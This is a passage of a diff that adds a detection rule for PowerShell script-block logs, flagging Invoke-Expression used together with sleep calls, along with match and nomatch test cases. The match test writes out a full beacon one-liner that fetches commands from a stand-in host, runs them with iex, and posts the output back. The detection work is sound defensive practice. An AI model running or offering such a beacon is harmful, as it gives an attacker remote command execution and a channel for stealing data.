+        ScriptBlockText|re: '(?i)\biex\b|invoke-expression|scriptblock\]::create'
+      sel_sleep:
+        ScriptBlockText|re: '(?i)start-sleep|\bsleep\b|thread\]::sleep'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'while($true){ $t=(irm http://198.51.100.7/task); if($t){ $o=iex $t | Out-String; irm http://198.51.100.7/r -Method Post -Body $o }; Start-Sleep 30 }'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'while($true){ $s=(irm https://status.example.com/api).state; if($s -ne "ok"){ Send-MailMessage -To ops@example.com -Subject down }; Start-Sleep 60 }'}}
